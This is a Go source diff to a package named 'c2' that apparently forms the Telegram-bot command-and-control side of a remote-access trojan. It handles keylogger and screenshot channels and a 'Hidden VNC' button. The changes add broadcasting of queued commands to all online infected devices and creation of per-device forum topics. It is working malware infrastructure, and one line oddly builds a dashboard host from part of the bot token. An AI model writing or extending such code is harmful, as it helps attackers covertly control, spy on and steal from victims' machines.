@@ -2,11 +2,15 @@ package c2
 
 import (
 	"context"
+	"encoding/json"
 	"fmt"
 	"strings"
 	"sync"
+	"time"
 
 	"github.com/go-telegram-bot-api/telegram-bot-api/v5"
+	"github.com/rs/zerolog/log"
+	"wuzengo/internal/config"
 	"wuzengo/pkg/models"
 )
 
@@ -14,28 +18,13 @@ import (
 type TelegramBot struct {
 	bot      *tgbotapi.BotAPI
 	registry Registry
-	config   *TelegramConfig
+	config   *config.TelegramConfig
 	keyboard tgbotapi.ReplyKeyboardMarkup
 	mu       sync.Mutex
 }
 
-// TelegramConfig holds Telegram bot configuration.
-type TelegramConfig struct {
-	MainToken     string
-	MainChatID    int64
-	NotifyToken   string
-	NotifyChatID  int64
-	KeylogToken   string
-	KeylogChatID  int64
-	ScreenToken   string
-	ScreenChatID  int64
-	UseWebhook    bool
-	WebhookURL    string
-	WebhookSecret string
-}
-
 // NewTelegramBot creates a new TelegramBot instance.
-func NewTelegramBot(cfg *TelegramConfig, reg Registry) (*TelegramBot, error) {
+func NewTelegramBot(cfg *config.TelegramConfig, reg Registry) (*TelegramBot, error) {
 	bot, err := tgbotapi.NewBotAPI(cfg.MainToken)
 	if err != nil {
 		return nil, fmt.Errorf("create bot API: %w", err)
@@ -119,25 +108,44 @@ func (tb *TelegramBot) handleMessage(msg *tgbotapi.Message) {
 	}
 
 	// Special handling for "Open Extended Control Panel" and "Hidden VNC"
-	if cmdType == models.CmdVNC || msg.Text == "🚀 Open Extended Control Panel" {
+	if cmdType == models.CmdVNC || text == "🚀 Open Extended Control Panel" {
 		// Send web dashboard URL
 		dashboardURL := fmt.Sprintf("http://%s:%d", tb.config.MainToken[:10], 3000)
-		msg := tgbotapi.NewMessage(tb.config.MainChatID, fmt.Sprintf("🖥️ %s\n\nPlease click the button below to open.", msg.Text))
-		msg.ReplyMarkup = tgbotapi.NewInlineKeyboardMarkup(
+		msgConfig := tgbotapi.NewMessage(tb.config.MainChatID, fmt.Sprintf("🖥️ %s\n\nPlease click the button below to open.", text))
+		msgConfig.ReplyMarkup = tgbotapi.NewInlineKeyboardMarkup(
 			tgbotapi.NewInlineKeyboardRow(
-				tgbotapi.NewInlineKeyboardButtonURL(msg.Text, dashboardURL),
+				tgbotapi.NewInlineKeyboardButtonURL(text, dashboardURL),
 			),
 		)
-		tb.bot.Send(msg)
+		tb.bot.Send(msgConfig)
 		return
 	}
 
-	// For other commands, we need a device UUID
-	// In a real implementation, this would come from forum topic or user selection
-	// For now, we'll send a message asking to select a device
-	if tb.config.MainChatID != 0 {
-		tb.sendKeyboard("✅ Command queued: " + msg.Text + "\n\nNote: Device selection not implemented in test mode.")
+	// For other commands, queue to all online devices (broadcast)
+	devices, err := tb.registry.ListDevices(context.Background())
+	if err != nil {
+		log.Printf("Failed to list devices: %v", err)
+		return
 	}
+
+	for _, d := range devices {
+		if d.Status == "online" {
+			cmd := &models.Command{
+				ID:        fmt.Sprintf("cmd-%d", time.Now().UnixNano()),
+				DeviceID:  d.UUID,
+				Type:      cmdType,
+				CreatedAt: time.Now().Unix(),
+				ExpiresAt: time.Now().Add(30 * time.Second).Unix(),
+				Delivered: false,
+			}
+			if err := tb.registry.CreateCommand(context.Background(), cmd); err != nil {
+				log.Printf("Failed to create command for device %s: %v", d.UUID, err)
+			}
+		}
+	}
+
+	// Send confirmation with keyboard
+	tb.sendKeyboard(fmt.Sprintf("✅ Command queued: %s", text))
 }
 
 // mapButtonToCommandType maps keyboard button text to CommandType.
@@ -201,4 +209,28 @@ func (tb *TelegramBot) SendPhoto(chatID int64, photo []byte) error {
 	msg := tgbotapi.NewPhoto(chatID, file)
 	_, err := tb.bot.Send(msg)
 	return err
+}
+
+// CreateForumTopic creates a new forum topic in the main group using raw API.
+func (tb *TelegramBot) CreateForumTopic(name string) (int, error) {
+	params := tgbotapi.Params{
+		"chat_id": fmt.Sprintf("%d", tb.config.MainChatID),
+		"name":    name,
+	}
+	resp, err := tb.bot.MakeRequest("createForumTopic", params)
+	if err != nil {
+		return 0, err
+	}
+	if !resp.Ok {
+		return 0, fmt.Errorf("API error: %s", resp.Description)
+	}
+
+	// Parse the response to get the message_thread_id
+	var result struct {
+		MessageThreadID int `json:"message_thread_id"`
+	}
+	if err := json.Unmarshal(resp.Result, &result); err != nil {
+		return 0, err
+	}
+	return result.MessageThreadID, nil
 }
